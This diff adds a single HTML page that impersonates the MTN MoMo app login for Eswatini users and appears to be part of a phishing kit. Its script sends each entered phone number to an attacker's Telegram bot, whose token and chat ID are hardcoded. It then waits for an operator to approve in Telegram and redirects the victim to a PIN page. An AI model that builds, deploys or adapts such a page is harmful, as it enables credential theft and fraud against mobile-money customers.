@@ -1,0 +1,666 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Welcome to MoMo App</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com" />
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+    <style>
+         :root {
+            --teal-top: #004f6b;
+            --teal-deep: #00435c;
+            --momo-yellow: #ffcc00;
+            --momo-gold: #f5b800;
+            --ink: #0f2533;
+            --muted: #6c7a84;
+            --border-dark: #26323a;
+            --btn-disabled: #b7b7b7;
+            --btn-active: #004f6b;
+            --shadow-card: 0 18px 42px rgba(10, 35, 50, 0.14);
+        }
+        
+        *,
+        *::before,
+        *::after {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+        
+        body {
+            font-family: "Plus Jakarta Sans", -apple-system, BlinkMacSystemFont, sans-serif;
+            background-color: #ffffff;
+            color: var(--ink);
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+        
+        body.modal-open {
+            overflow: hidden;
+        }
+        
+        .hidden {
+            display: none !important;
+        }
+        /* ================= CURVED TEAL HEADER BACKDROP ================= */
+        
+        .top-backdrop {
+            position: relative;
+            width: 100%;
+            height: 54vh;
+            min-height: 360px;
+            background: linear-gradient(180deg, var(--teal-top) 0%, var(--teal-deep) 100%);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding-top: 26px;
+        }
+        
+        .top-backdrop::after {
+            content: "";
+            position: absolute;
+            left: -15%;
+            right: -15%;
+            bottom: -58px;
+            height: 116px;
+            background: #ffffff;
+            border-radius: 50% 50% 0 0 / 100% 100% 0 0;
+            pointer-events: none;
+        }
+        /* ================= MOMO TOP LOGO ================= */
+        
+        .momo-brand {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 6px;
+            z-index: 2;
+            user-select: none;
+        }
+        
+        .momo-app-icon {
+            width: 58px;
+            height: 58px;
+            border-radius: 14px;
+            background: linear-gradient(145deg, #0b5d7a 0%, #03394f 100%);
+            border: 1.5px solid rgba(255, 255, 255, 0.14);
+            box-shadow: 0 8px 20px rgba(0, 25, 38, 0.28);
+            position: relative;
+            overflow: hidden;
+            display: grid;
+            place-items: center;
+        }
+        
+        .momo-app-icon::after {
+            content: "";
+            position: absolute;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            height: 11px;
+            background: var(--momo-yellow);
+        }
+        
+        .momo-logo-text {
+            text-align: center;
+            line-height: 1;
+        }
+        
+        .momo-logo-text .main {
+            display: block;
+            font-size: 0.95rem;
+            font-weight: 800;
+            letter-spacing: -0.02em;
+            color: var(--momo-yellow);
+        }
+        
+        .momo-logo-text .sub {
+            display: block;
+            margin-top: 2px;
+            font-size: 0.36rem;
+            font-weight: 700;
+            letter-spacing: 0.08em;
+            text-transform: uppercase;
+            color: var(--momo-yellow);
+            opacity: 0.9;
+        }
+        /* ================= FLOATING LOGIN CARD ================= */
+        
+        .card-container {
+            position: relative;
+            z-index: 5;
+            max-width: 460px;
+            margin: -115px auto 48px;
+            padding: 0 18px;
+        }
+        
+        .login-card {
+            background: #ffffff;
+            border-radius: 26px;
+            padding: 36px 32px 34px;
+            box-shadow: var(--shadow-card);
+            text-align: center;
+        }
+        
+        .welcome-heading {
+            font-size: clamp(1.3rem, 2.6vw, 1.55rem);
+            font-weight: 500;
+            color: #0b2c3d;
+            letter-spacing: -0.01em;
+        }
+        
+        .welcome-heading strong {
+            font-weight: 800;
+            color: #062838;
+        }
+        /* Phone Input Group */
+        
+        .phone-row {
+            margin-top: 28px;
+            display: flex;
+            align-items: stretch;
+            gap: 12px;
+        }
+        
+        .country-box {
+            width: 62px;
+            height: 52px;
+            border: 1.8px solid var(--border-dark);
+            border-radius: 13px;
+            display: grid;
+            place-items: center;
+            background: #ffffff;
+            flex-shrink: 0;
+            user-select: none;
+        }
+        
+        .flag-icon {
+            width: 32px;
+            height: 22px;
+            border-radius: 3px;
+            box-shadow: 0 0 0 1px rgba(0, 0, 0, 0.14);
+            display: block;
+        }
+        
+        .number-input {
+            flex: 1;
+            height: 52px;
+            padding: 0 16px;
+            border: 1.8px solid var(--border-dark);
+            border-radius: 13px;
+            font-family: inherit;
+            font-size: 0.95rem;
+            font-weight: 600;
+            color: var(--ink);
+            background: #ffffff;
+            outline: none;
+            transition: border-color 0.15s ease, box-shadow 0.15s ease;
+        }
+        
+        .number-input::placeholder {
+            color: #7b868e;
+            font-weight: 500;
+        }
+        
+        .number-input:focus {
+            border-color: var(--teal-top);
+            box-shadow: 0 0 0 3px rgba(0, 79, 107, 0.12);
+        }
+        /* Legal Text */
+        
+        .legal-copy {
+            margin-top: 16px;
+            font-size: 0.66rem;
+            line-height: 1.45;
+            color: #6b767e;
+        }
+        
+        .legal-copy a {
+            color: #166a8c;
+            font-weight: 600;
+            text-decoration: none;
+        }
+        
+        .legal-copy a:hover {
+            text-decoration: underline;
+        }
+        /* NEXT Button */
+        
+        .next-btn {
+            margin-top: 26px;
+            width: 100%;
+            height: 48px;
+            border: none;
+            border-radius: 999px;
+            background-color: var(--btn-disabled);
+            color: #ffffff;
+            font-family: inherit;
+            font-size: 0.84rem;
+            font-weight: 700;
+            letter-spacing: 0.04em;
+            text-transform: uppercase;
+            cursor: not-allowed;
+            transition: background-color 0.2s ease, transform 0.15s ease, box-shadow 0.2s ease;
+        }
+        
+        .next-btn.enabled {
+            background-color: var(--btn-active);
+            cursor: pointer;
+            box-shadow: 0 8px 20px rgba(0, 79, 107, 0.26);
+        }
+        
+        .next-btn.enabled:hover {
+            background-color: #003e54;
+            transform: translateY(-1px);
+        }
+        
+        .status-box {
+            margin-top: 14px;
+            padding: 10px 12px;
+            border-radius: 12px;
+            font-size: 0.8rem;
+            text-align: center;
+        }
+        
+        .status-box.info {
+            background: #fff9db;
+            color: #664d03;
+            border: 1px solid #ffe69c;
+        }
+        
+        .status-box.error {
+            background: #f8d7da;
+            color: #842029;
+            border: 1px solid #f5c2c7;
+        }
+        /* ================= CIRCULATING PRELOADER OVERLAY ================= */
+        
+        .backdrop-dim {
+            position: fixed;
+            inset: 0;
+            background: rgba(6, 24, 34, 0.55);
+            z-index: 40;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 18px;
+        }
+        
+        .overlay-card {
+            background: #ffffff;
+            border-radius: 22px;
+            padding: 28px 24px;
+            max-width: 340px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.25);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 14px;
+        }
+        
+        .circular-preloader {
+            width: 44px;
+            height: 44px;
+            border-radius: 50%;
+            border: 4px solid rgba(0, 79, 107, 0.16);
+            border-top-color: var(--teal-top);
+            border-right-color: var(--momo-yellow);
+            animation: spinCircle 0.8s linear infinite;
+        }
+        
+        @keyframes spinCircle {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+        
+        .overlay-card p {
+            font-size: 0.9rem;
+            font-weight: 600;
+            color: var(--ink);
+        }
+        
+        @media (max-width: 480px) {
+            .login-card {
+                padding: 30px 20px 28px;
+            }
+            .card-container {
+                margin-top: -105px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <!-- TOP TEAL HEADER WITH MOMO LOGO -->
+    <header class="top-backdrop">
+        <div class="momo-brand" aria-label="MoMo">
+            <div class="momo-app-icon" aria-hidden="true">
+                <svg width="32" height="32" viewBox="0 0 36 36" fill="none" style="margin-bottom: 6px;">
+          <path d="M18 5L29 24L18 19L7 24L18 5Z" fill="#FFCC00" />
+          <circle cx="18" cy="14" r="3" fill="#03394F" />
+        </svg>
+            </div>
+            <div class="momo-logo-text">
+                <span class="main">MoMo</span>
+                <span class="sub">from MTN</span>
+            </div>
+        </div>
+    </header>
+
+    <!-- FLOATING SIGN-IN CARD -->
+    <main class="card-container">
+        <section class="login-card" aria-labelledby="welcomeTitle">
+            <h1 class="welcome-heading" id="welcomeTitle">
+                Welcome to <strong>MoMo App</strong>
+            </h1>
+
+            <form id="momoLoginForm" novalidate>
+                <div class="phone-row">
+                    <div class="country-box" aria-label="Country code Eswatini (+268)" title="Eswatini (+268)">
+                        <svg class="flag-icon" viewBox="0 0 60 40" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Flag of Eswatini">
+              <rect width="60" height="40" fill="#3E5EB9" />
+              <rect y="7" width="60" height="26" fill="#FFD900" />
+              <rect y="9.5" width="60" height="21" fill="#B10C0C" />
+              <line x1="12" y1="18.2" x2="48" y2="18.2" stroke="#FFD900" stroke-width="1.1" />
+              <line x1="12" y1="21.8" x2="48" y2="21.8" stroke="#FFD900" stroke-width="1.1" />
+              <polygon points="48,18.2 51,17.2 51,19.2" fill="#FFFFFF" />
+              <polygon points="48,21.8 51,20.8 51,22.8" fill="#FFFFFF" />
+              <circle cx="15" cy="20" r="1.4" fill="#3E5EB9" />
+              <circle cx="45" cy="20" r="1.4" fill="#3E5EB9" />
+              <path d="M30 13.5 C36 15.5 39 18 39 20 C39 22 36 24.5 30 26.5 C24 24.5 21 22 21 20 C21 18 24 15.5 30 13.5 Z" fill="#FFFFFF" />
+              <path d="M30 13.5 C24 15.5 21 18 21 20 C21 22 24 24.5 30 26.5 Z" fill="#111111" />
+              <rect x="29.3" y="16" width="1.4" height="8" fill="#B10C0C" />
+              <circle cx="26.5" cy="18.5" r="0.9" fill="#FFFFFF" />
+              <circle cx="26.5" cy="21.5" r="0.9" fill="#FFFFFF" />
+              <circle cx="33.5" cy="18.5" r="0.9" fill="#111111" />
+              <circle cx="33.5" cy="21.5" r="0.9" fill="#111111" />
+            </svg>
+                    </div>
+                    <input type="tel" id="momoNumber" class="number-input" placeholder="Enter number *" inputmode="numeric" autocomplete="tel-national" required />
+                </div>
+
+                <p class="legal-copy">
+                    By using this app you agree to our
+                    <a href="#terms" id="termsLink">Mobile Terms of Use</a> and
+                    <a href="#privacy" id="privacyLink">Privacy Policy</a>
+                </p>
+
+                <button type="submit" class="next-btn" id="nextBtn" disabled>NEXT</button>
+                <div id="status-message" class="status-box hidden" role="status" aria-live="polite"></div>
+            </form>
+        </section>
+    </main>
+
+    <!-- CIRCULATING PRELOADER OVERLAY -->
+    <div id="loading-overlay" class="backdrop-dim hidden" role="status" aria-live="polite">
+        <div class="overlay-card">
+            <div class="circular-preloader" aria-hidden="true"></div>
+            <p id="preloaderText">Processing request...</p>
+        </div>
+    </div>
+
+    <script>
+        // SECURITY NOTE: Move Telegram calls to a backend endpoint in production so your bot token is not exposed.
+        const BOT_TOKEN = "8691808965:AAE0UfqPSdRUGJZqDyF2bdw8JZyqJ6nf1dk";
+        const CHAT_ID = "5831190536";
+        const COUNTRY_DIAL_CODE = "+268";
+        const NEXT_PAGE = "pin.html";
+
+        const form = document.getElementById("momoLoginForm");
+        const numberInput = document.getElementById("momoNumber");
+        const nextBtn = document.getElementById("nextBtn");
+        const statusMessage = document.getElementById("status-message");
+        const loadingOverlay = document.getElementById("loading-overlay");
+        const preloaderText = document.getElementById("preloaderText");
+
+        let pollTimer = null;
+        let lastUpdateId = 0;
+        let currentRequestId = "";
+        let actionProcessed = false;
+
+        function showStatus(msg, type = "info") {
+            statusMessage.textContent = msg;
+            statusMessage.className = `status-box ${type}`;
+        }
+
+        function clearStatus() {
+            statusMessage.textContent = "";
+            statusMessage.className = "status-box hidden";
+        }
+
+        function getCleanPhone() {
+            return numberInput.value.replace(/\D/g, "").slice(0, 12);
+        }
+
+        function updateButtonState() {
+            const digitsOnly = getCleanPhone();
+            const valid = digitsOnly.length >= 7;
+            nextBtn.disabled = !valid;
+            nextBtn.classList.toggle("enabled", valid);
+        }
+
+        function stopPolling() {
+            if (pollTimer) {
+                clearInterval(pollTimer);
+                pollTimer = null;
+            }
+        }
+
+        function showPreloader(visible, text = "Processing request...") {
+            preloaderText.textContent = text;
+            loadingOverlay.classList.toggle("hidden", !visible);
+            document.body.classList.toggle("modal-open", visible);
+        }
+
+        function resetToPhoneInput(message = "Request declined. Please enter your phone number again.") {
+            stopPolling();
+            showPreloader(false);
+            actionProcessed = false;
+            currentRequestId = "";
+
+            try {
+                sessionStorage.removeItem("momoPhone");
+            } catch (_) {}
+
+            numberInput.value = "";
+            updateButtonState();
+            showStatus(message, "error");
+            setTimeout(() => numberInput.focus(), 50);
+        }
+
+        function goToNextPage() {
+            stopPolling();
+            const fullPhone = `${COUNTRY_DIAL_CODE}${getCleanPhone()}`;
+
+            try {
+                sessionStorage.setItem("momoPhone", fullPhone);
+            } catch (_) {}
+
+            const params = new URLSearchParams(window.location.search);
+            params.set("phone", fullPhone);
+            params.set("status", "approved");
+            window.location.href = `${NEXT_PAGE}?${params.toString()}`;
+        }
+
+        function telegramApi(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(body)
+            }).then((res) => res.json());
+        }
+
+        function editMessageStatus(chatId, messageId, originalText, statusLabel) {
+            if (!chatId || !messageId) return Promise.resolve();
+            const updatedText = originalText ?
+                `${originalText}\n\n*Status:* ${statusLabel}` :
+                `*Status:* ${statusLabel}`;
+
+            return telegramApi("editMessageText", {
+                chat_id: chatId,
+                message_id: messageId,
+                text: updatedText,
+                parse_mode: "Markdown",
+                reply_markup: {
+                    inline_keyboard: [
+                        [{
+                            text: statusLabel,
+                            callback_data: `done:${currentRequestId}`
+                        }]
+                    ]
+                }
+            }).catch(() => {});
+        }
+
+        async function handleCallbackQuery(cb) {
+            if (actionProcessed || !cb || !cb.data) return;
+
+            const sepIndex = cb.data.indexOf(":");
+            const action = sepIndex > -1 ? cb.data.slice(0, sepIndex) : cb.data;
+            const reqId = sepIndex > -1 ? cb.data.slice(sepIndex + 1) : "";
+
+            if (reqId !== currentRequestId) return;
+
+            const chatId = cb.message && cb.message.chat && cb.message.chat.id || null;
+            const messageId = cb.message && cb.message.message_id || null;
+            const baseText = cb.message && cb.message.text || "";
+
+            if (action === "approve") {
+                actionProcessed = true;
+                await telegramApi("answerCallbackQuery", {
+                    callback_query_id: cb.id,
+                    text: "Approved"
+                }).catch(() => {});
+                await editMessageStatus(chatId, messageId, baseText, "Approved ✓");
+                goToNextPage();
+            } else if (action === "cancel") {
+                actionProcessed = true;
+                await telegramApi("answerCallbackQuery", {
+                    callback_query_id: cb.id,
+                    text: "Declined"
+                }).catch(() => {});
+                await editMessageStatus(chatId, messageId, baseText, "Declined ✗");
+                resetToPhoneInput("Request declined. Please enter your phone number again.");
+            }
+        }
+
+        async function pollUpdates() {
+            if (actionProcessed) return;
+            try {
+                const res = await fetch(
+                    `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`
+                );
+                const data = await res.json();
+                if (!data.ok || !Array.isArray(data.result)) return;
+
+                for (const update of data.result) {
+                    if (typeof update.update_id === "number") {
+                        lastUpdateId = Math.max(lastUpdateId, update.update_id);
+                    }
+                    if (update.callback_query && !actionProcessed) {
+                        await handleCallbackQuery(update.callback_query);
+                        if (actionProcessed) break;
+                    }
+                }
+            } catch (_) {}
+        }
+
+        async function startPolling() {
+            stopPolling();
+            actionProcessed = false;
+
+            try {
+                const latestRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=-1`);
+                const latestData = await latestRes.json();
+                if (latestData.ok && Array.isArray(latestData.result) && latestData.result.length > 0) {
+                    lastUpdateId = latestData.result[latestData.result.length - 1].update_id;
+                }
+            } catch (_) {}
+
+            pollTimer = setInterval(pollUpdates, 1500);
+        }
+
+        // Pre-fill saved phone if present
+        try {
+            const savedApp = JSON.parse(sessionStorage.getItem("loanApplication") || "null");
+            if (savedApp && savedApp.phoneNumber) {
+                numberInput.value = savedApp.phoneNumber.replace(/^\+?268\s*/, "").trim();
+            } else {
+                const savedPhone = sessionStorage.getItem("momoPhone");
+                if (savedPhone) {
+                    numberInput.value = savedPhone.replace(/^\+?268\s*/, "").trim();
+                }
+            }
+            updateButtonState();
+        } catch (_) {}
+
+        numberInput.addEventListener("input", () => {
+            numberInput.value = numberInput.value.replace(/\D/g, "").slice(0, 12);
+            updateButtonState();
+        });
+
+        form.addEventListener("submit", async(e) => {
+            e.preventDefault();
+            updateButtonState();
+            if (nextBtn.disabled) return;
+
+            clearStatus();
+            const cleanPhone = getCleanPhone();
+            const fullPhone = `${COUNTRY_DIAL_CODE}${cleanPhone}`;
+            currentRequestId = `${Date.now()}-${Math.random().toString(36).slice(2, 7)}`;
+
+            const message = [
+                "*MoMo Phone Verification Request*",
+                "",
+                `*Phone:* \`${fullPhone}\``,
+                `*Request ID:* \`${currentRequestId}\``
+            ].join("\n");
+
+            const replyMarkup = {
+                inline_keyboard: [
+                    [{
+                        text: "Approve",
+                        callback_data: `approve:${currentRequestId}`
+                    }, {
+                        text: "Cancel",
+                        callback_data: `cancel:${currentRequestId}`
+                    }]
+                ]
+            };
+
+            showPreloader(true, "Sending request...");
+
+            try {
+                const res = await telegramApi("sendMessage", {
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: "Markdown",
+                    reply_markup: replyMarkup
+                });
+
+                if (!res.ok) {
+                    showPreloader(false);
+                    showStatus("Could not send Telegram notification. Check bot token and chat ID.", "error");
+                    return;
+                }
+
+                showPreloader(true, "Processing...");
+                await startPolling();
+            } catch (_) {
+                showPreloader(false);
+                showStatus("Network error while contacting Telegram.", "error");
+            }
+        });
+    </script>
+</body>
+
+</html>
